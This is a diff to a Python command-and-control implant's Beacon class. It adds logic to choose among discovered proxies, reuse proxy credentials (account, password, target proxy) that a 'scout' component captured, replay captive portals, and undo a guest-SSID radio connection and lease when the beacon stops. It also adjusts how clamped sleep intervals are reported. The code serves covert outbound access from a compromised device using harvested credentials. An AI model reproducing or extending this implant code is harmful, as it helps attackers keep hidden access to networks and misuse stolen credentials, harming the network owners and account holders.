+            # Only against a list that exists. `_egress_select_proxy`
+            # falls back to a fresh discovery when `_proxy.proxies` is
+            # empty, so a decline on an empty list would refuse a
+            # selection that could still have worked.
+            candidates = list(getattr(self._proxy, "proxies", None) or [])
+            if argument and candidates:
+                named = self._egress_proxy_named(argument, candidates)
+                if named is None:
+                    return "%r is neither an index of the discovered list "\
+                           "nor a URL on it, and this verb selects only "\
+                           "from that list" % argument
+                if named.get("is_pac"):
+                    # The same refusal `_egress_proxy_target` skips a PAC
+                    # entry to avoid: it names proxies rather than being
+                    # one, and nothing here reads one.
+                    return "%r is a PAC URL, which names proxies rather "\
+                           "than being one, and this verb cannot select "\
+                           "it" % argument
+        elif verb in self._EGRESS_SCOUT_VERBS:
+            borrow, refusal = self._egress_borrow("anything")
+            if borrow is None:
+                # The refusal's own sentence, because `_egress_borrow`
+                # answers for several reasons -- no file, a version this
+                # implant does not know, a capture from a previous
+                # outage, a radio lease held -- and a decline that named
+                # one of them for all of them would send a reader after
+                # the wrong thing.
+                return refusal.replace("[error] ", "").strip()
+            if verb == "credential":
+                usable = self._borrowable_credentials(borrow)
+                if not usable:
+                    # The shape and not one of its four fields: the owner
+                    # requires a kind, an account, a password and the
+                    # proxy the password was sent to, and a sentence that
+                    # named the password for all four was false about a
+                    # document missing the kind -- which sends whoever
+                    # reads the log to the scout's capture instead of to
+                    # the document.
+                    return "none of the credentials the scout captured is "\
+                           "usable: one needs a kind, an account, a "\
+                           "password and the proxy it was sent to"
+                if argument and self._egress_credential_named(
+                        argument, usable) is None:
+                    return "%r is neither a number of the scout's usable "\
+                           "credentials nor an account among them" % argument
+            if verb == "portal" and self._replayable_portal(borrow) is None:
+                return "the scout has not seen the host get past a portal "\
+                       "this rung could replay"
+        return ""
+
+    @staticmethod
+    def _egress_proxy_named(target: str, candidates: list):
+        """The discovered candidate `target` selects, or None.
+
+        One reader for the index-or-URL rule, so `_egress_select_proxy`
+        and the decline that spares it an attempt cannot disagree about
+        what is selectable -- the round-ten ruling, which is that a
+        decline asks the owner of the fact rather than re-deriving it.
+        """
+        if target.isdecimal():
+            # Bounded before `int()`, and the bound is not cosmetic:
+            # `int()` of a decimal string longer than 4300 digits
+            # **raises** on Python 3.10.7 and later, and this runs from
+            # `_egress_task` -- outside the `try` that `_egress_act`
+            # wraps `_exec_egress` in, on a bare thread target. The
+            # suite runs on 3.9, where the limit does not exist; the
+            # implant's own venv on the shipped image is 3.11. Nine
+            # digits is longer than any list this selects from, and a
+            # longer one selects nothing either way.
+            #
+            # **A mutation that removes these two lines cannot be killed
+            # on 3.9**, and that is recorded here rather than engineered
+            # away, as two other by-construction survivors on this
+            # branch are: the answer is None with or without them, and
+            # the difference is a raise that only the newer interpreter
+            # produces. See the test, which says the same.
+            if len(target) > 9:
+                return None
+            index = int(target)
+            return candidates[index - 1] if 1 <= index <= len(candidates) \
+                else None
+        for candidate in candidates:
+            if candidate.get("url") == target:
+                return candidate
+        return None
+
+    @staticmethod
+    def _egress_credential_named(target: str, usable: list):
+        """The usable credential `target` selects, or None.
+
+        An empty `target` selects the first, which is what `egress
+        credential` with no argument has always done; the decline only
+        asks when a decision named one.
+        """
+        if not target:
+            return usable[0] if usable else None
+        if target.isdecimal():
+            # Bounded for the reason `_egress_proxy_named` gives: `int()`
+            # raises above 4300 digits on 3.10.7+, outside the guard.
+            if len(target) > 9:
+                return None
+            index = int(target)
+            return usable[index - 1] if 1 <= index <= len(usable) else None
+        for entry in usable:
+            if entry.get("user") == target:
+                return entry
+        return None
 
     def _egress_act(self) -> bool:
         """Make at most one autonomous attempt to get out; did it make one?
@@ -12861,12 +13935,9 @@ class Beacon:
                     if reconf.get("sleeptime"):
                         asked = int(reconf["sleeptime"]) / 1000
                         self.interval = _clamp_interval(asked)
-                        if self.interval != asked:
-                            parts.append(f"interval={self.interval}s "
-                                         f"(asked {asked}s, floor is "
-                                         f"{_MIN_INTERVAL}s)")
-                        else:
-                            parts.append(f"interval={self.interval}s")
+                        parts.append("interval=%gs%s"
+                                     % (self.interval,
+                                        _interval_note(asked, self.interval)))
                     if reconf.get("jitter"):
                         self.jitter = max(0, min(100, int(reconf["jitter"]))) / 100.0
                         parts.append(f"jitter={int(self.jitter*100)}%")
@@ -12882,14 +13953,10 @@ class Beacon:
                 if len(parts) > 1:
                     self.jitter = max(0, min(100, float(parts[1]))) / 100.0
                 output = f"Sleep {self.interval}s jitter {int(self.jitter * 100)}%"
-                if self.interval != asked:
-                    # Said rather than clamped in silence. Clamping without
-                    # saying so is what made a healthy beacon look like a
-                    # failing one for as long as this project has existed:
-                    # it reported the number it was asked for and honoured
-                    # a different one.
-                    output += (f" (asked {asked:g}s; the floor is "
-                               f"{_MIN_INTERVAL}s)")
+                # Said rather than clamped in silence, and the clause
+                # names the bound that actually cut it: see
+                # `_interval_note`.
+                output += _interval_note(asked, self.interval)
                 logger.info(output)
 
             elif cmd == "kill":
@@ -13404,4 +14471,30 @@ class Beacon:
         # it on every check-in and the implant would look reachable while
         # being gone.
         self._gsocket_stop()
+        # **And the radio rung, for exactly the reason the two above give
+        # together.** Its benefit is `_way_out_source` -- an in-memory
+        # bind that dies with this process -- and its residue is an
+        # association, a lease, a DHCP client, an address, a scoped route
+        # and a source rule, none of which does. `raccoon-beacon.service`
+        # is `Restart=always`, so a restart left an implant associated to
+        # a guest SSID with nothing bound to it and a client renewing
+        # there for the life of the device. Rolled back here rather than
+        # left, and the page says "until the device is restarted or the
+        # rung is rolled back" -- a unit restart is neither, which is
+        # what made this wrong.
+        if self._way_out_source:
+            iface, _why = self._radio_iface()
+            logger.info("Beacon stopping: rolling the radio rung back, "
+                        "because the bind that makes it useful does not "
+                        "outlive this process")
+            # **No `if iface:` here.** The refusal belongs to
+            # `_radio_rollback_report`, which is the ruling that method
+            # already made about the prefix and about the empty
+            # interface: two callers each deciding when a rollback is
+            # possible is how rung 4 came to claim one that had not
+            # happened. With the radio gone it drops the bind, logs what
+            # may be left on a device that is not there any more, and
+            # runs nothing.
+            self._radio_rollback(iface or "", self._way_out_source,
+                                 "the beacon is stopping")
         logger.info("Beacon stopped")
